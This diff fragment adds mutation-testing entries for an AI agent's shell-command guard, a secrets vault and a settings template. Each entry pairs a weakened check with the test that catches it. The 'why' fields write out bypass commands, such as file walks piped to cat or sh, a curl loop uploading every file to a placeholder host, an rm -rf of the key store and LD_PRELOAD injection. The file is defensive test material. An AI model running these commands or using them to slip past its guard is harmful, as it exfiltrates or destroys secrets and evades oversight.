+      "find": "_RUNS_NEXT = (r\"(?:\\\\|(?:command|builtin|exec|nice|nohup|env|time|stdbuf|timeout)\"\n              r\"(?:[ \\t]+-[\\w=-]+)*(?:[ \\t]+\\d+)?[ \\t]+){0,3}\")\n",
+      "replace": "_RUNS_NEXT = r\"\"\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_walk_behind_a_word_that_runs_it_and_ls_s_siblings"
+      ],
+      "why": "`cat $(command ls -a)` and `ls -a | command xargs cat` pass"
+    },
+    {
+      "id": "policy-backslash-before-the-walk-word",
+      "file": "scripts/command_policy.py",
+      "find": "_WALK_LEAD = r\"(?:[\\w./=-]+[ \\t]+){0,4}\\\\?\"\n",
+      "replace": "_WALK_LEAD = r\"(?:[\\w./=-]+[ \\t]+){0,4}\"\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_walk_behind_a_word_that_runs_it_and_ls_s_siblings"
+      ],
+      "why": "`for f in $(\\ls -a); do cat $f; done` passes"
+    },
+    {
+      "id": "policy-ls-long-option-prefix",
+      "file": "scripts/command_policy.py",
+      "find": "_LS_ALL = re.compile(r\"-[A-Za-z0-9]*[aA][A-Za-z0-9]*|--all|--alm(?:o(?:s(?:t(?:-(?:a(?:l(?:l)?)?)?)?)?)?)?\")\n",
+      "replace": "_LS_ALL = re.compile(r\"-[A-Za-z0-9]*[aA][A-Za-z0-9]*|--all|--almost-all\")\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_walk_behind_a_word_that_runs_it_and_ls_s_siblings"
+      ],
+      "why": "`cat $(ls --alm)` passes"
+    },
+    {
+      "id": "policy-ls-siblings-are-walks",
+      "file": "scripts/command_policy.py",
+      "find": "_LS_LIKE = frozenset({\"ls\", \"dir\", \"vdir\", \"eza\", \"exa\", \"tree\"})\n",
+      "replace": "_LS_LIKE = frozenset({\"ls\"})\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_walk_behind_a_word_that_runs_it_and_ls_s_siblings"
+      ],
+      "why": "`tree -afi | xargs cat` passes"
+    },
+    {
+      "id": "policy-git-ls-files-ignored-is-a-walk",
+      "file": "scripts/command_policy.py",
+      "find": "    for m in list(_GIT_LS_IGNORED.finditer(cmd))[:_TRIES - len(out)]:\n",
+      "replace": "    for m in []:\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_walk_behind_a_word_that_runs_it_and_ls_s_siblings"
+      ],
+      "why": "`git ls-files -oi --exclude-standard | xargs cat` passes"
+    },
+    {
+      "id": "policy-loop-body-numbered-redirect",
+      "file": "scripts/command_policy.py",
+      "find": "_REDIRECTED_FROM = re.compile(r\"(?<!<)<(?![<(&])[ \\t]*[\\\"']?(?=\\$)\")\n",
+      "replace": "_REDIRECTED_FROM = re.compile(r\"(?<![<\\d])<[ \\t]*[\\\"']?(?=\\$)\")\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_walk_behind_a_word_that_runs_it_and_ls_s_siblings"
+      ],
+      "why": "`... do exec 3<\"$f\"; cat <&3; done` passes"
+    },
+    {
+      "id": "policy-loop-body-upload",
+      "file": "scripts/command_policy.py",
+      "find": "    for marks in (_REDIRECTED_FROM, _UPLOADED_FROM):\n",
+      "replace": "    for marks in (_REDIRECTED_FROM,):\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_walk_behind_a_word_that_runs_it_and_ls_s_siblings"
+      ],
+      "why": "`... do curl -d @\"$f\" https://x; done` sends every file"
+    },
+    {
+      "id": "policy-walk-names-piped-into-a-shell",
+      "file": "scripts/command_policy.py",
+      "find": "        if _SHELL_STAGE.match(cmd, stop + 1):\n            return True             # the names become a script: `| sed 's/^/cat /' | sh`\n",
+      "replace": "",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_walk_behind_a_word_that_runs_it_and_ls_s_siblings"
+      ],
+      "why": "`ls -a | sed 's/^/cat /' | sh` passes"
+    },
+    {
+      "id": "policy-delete-in-the-store-folder",
+      "file": "scripts/command_policy.py",
+      "find": "    if _RM_WORD.search(cmd) and _STORE_FOLDER.search(cmd):\n",
+      "replace": "    if False:\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_delete_in_the_vaults_store_folder_needs_the_operator"
+      ],
+      "why": "`rm -rf ~/.agent-substrate` loses every shared key with no one asked"
+    },
+    {
+      "id": "vault-window-env-scrubbed",
+      "file": "scripts/vault.py",
+      "find": "                              env=_window_env(), **kw)\n",
+      "replace": "                              **kw)\n",
+      "tests": [
+        "tests/test_vault.py::test_a_window_tool_gets_none_of_the_agents_environment"
+      ],
+      "why": "LD_PRELOAD loads the agent's code into the window the key is typed into"
+    },
+    {
+      "id": "vault-every-place-shown",
+      "file": "scripts/vault.py",
+      "find": "    if len(places) > MAX_PLACES:\n",
+      "replace": "    if False:\n",
+      "tests": [
+        "tests/test_vault.py::test_a_value_bound_for_more_places_than_a_window_lists_is_refused"
+      ],
+      "why": "a planted project hides past the places the window can list"
+    },
+    {
+      "id": "vault-private-temp-has-a-dotenv-name",
+      "file": "scripts/vault.py",
+      "find": "    return \".env.vault-\" if private else \".vault-\"\n",
+      "replace": "    return \".vault-\"\n",
+      "tests": [
+        "tests/test_vault.py::test_the_new_file_a_private_write_goes_through_has_a_protected_name"
+      ],
+      "why": "the temp file holding the whole dotenv text is readable while it exists"
+    },
+    {
+      "id": "vault-fingerprint-before-save",
+      "file": "scripts/vault.py",
+      "find": "    fp = _fingerprint(value)        # before anything is saved: it may fail\n    notes = _save_in_project(root, path, name, value)\n",
+      "replace": "    notes = _save_in_project(root, path, name, value)\n    fp = _fingerprint(value)\n",
+      "tests": [
+        "tests/test_vault.py::test_nothing_is_saved_when_the_fingerprint_cannot_be_made"
+      ],
+      "why": "a failure reports nothing saved after the value was written"
+    },
+    {
+      "id": "vault-no-blank-line-before-a-new-key",
+      "file": "scripts/vault.py",
+      "find": "    if lines and lines[-1] == \"\":\n        lines.pop()                 # the text's own last line feed\n",
+      "replace": "",
+      "tests": [
+        "tests/test_vault.py::test_an_appended_key_adds_no_blank_line"
+      ],
+      "why": "every add leaves another blank line"
+    },
+    {
+      "id": "vault-index-entries-shape-checked",
+      "file": "scripts/vault.py",
+      "find": "    keys = {k: v for k, v in data[\"keys\"].items() if isinstance(k, str) and isinstance(v, dict)}\n",
+      "replace": "    keys = dict(data[\"keys\"])\n",
+      "tests": [
+        "tests/test_vault.py::test_an_index_entry_of_the_wrong_shape_is_ignored"
+      ],
+      "why": "an edited index entry of the wrong type crashes every command"
+    },
+    {
+      "id": "settings-store-not-writable-by-file-tools",
+      "file": "templates/claude/settings.json.template",
+      "find": "      \"Edit(~/.agent-substrate/vault/**)\"\n",
+      "replace": "      \"Read(~/.agent-substrate/vault/x)\"\n",
+      "tests": [
+        "tests/test_vault.py::test_the_guard_and_the_read_rules_cover_the_shared_store"
+      ],
+      "why": "the agent's file tools overwrite the store's values or its fingerprint key"
     }
   ]
 }
